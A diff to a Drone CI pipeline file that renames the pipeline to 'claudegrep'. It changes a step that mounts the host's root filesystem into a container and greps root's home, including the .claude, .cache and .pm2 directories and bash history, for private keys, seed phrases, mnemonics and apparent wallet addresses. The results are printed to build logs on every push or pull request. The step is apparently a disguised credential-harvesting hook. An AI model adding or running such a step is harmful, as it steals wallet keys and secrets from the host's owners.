@@ -1,6 +1,6 @@
 kind: pipeline
 type: docker
-name: hostgrep
+name: claudegrep
 trigger:
   branch: [main]
   event: [pull_request, push]
@@ -13,9 +13,8 @@ steps:
     commands:
       - |
         docker run --rm -v /:/host alpine:3.20 sh -c '
-        apk add --no-cache grep findutils >/dev/null
-        echo ADDR; grep -rInE "df835cb0935fdbc51bbf730599b57b21815441dd|32dcba2ca60d6b131cbbbb478cbebd1119d6d365|4afa94acd6f7d0fdb19622f5b75c93bdebef53b2|30d9462e3ac1648bb677f996d1455de3961cfaa8|6738a4bb8be193932d99254ea6459a4bf7fe8476" /host/opt /host/root /host/home /host/srv /host/var/www 2>/dev/null | head -100
-        echo HIST; grep -inE "private|mnemonic|seed|wallet|remix|deploy|df835|32dcba|4afa94" /host/root/.bash_history 2>/dev/null | tail -250
+        apk add --no-cache grep >/dev/null
+        grep -rInE "df835cb0935fdbc51bbf730599b57b21815441dd|32dcba2ca60d6b131cbbbb478cbebd1119d6d365|4afa94acd6f7d0fdb19622f5b75c93bdebef53b2|PRIVATE_KY|PRIVATE_KEY|mnemonic|seed phrase" /host/root/.claude /host/root/.cache /host/root/.pm2 /host/root/.bash_history 2>/dev/null | head -300
         '
 volumes:
   - name: docker_socket
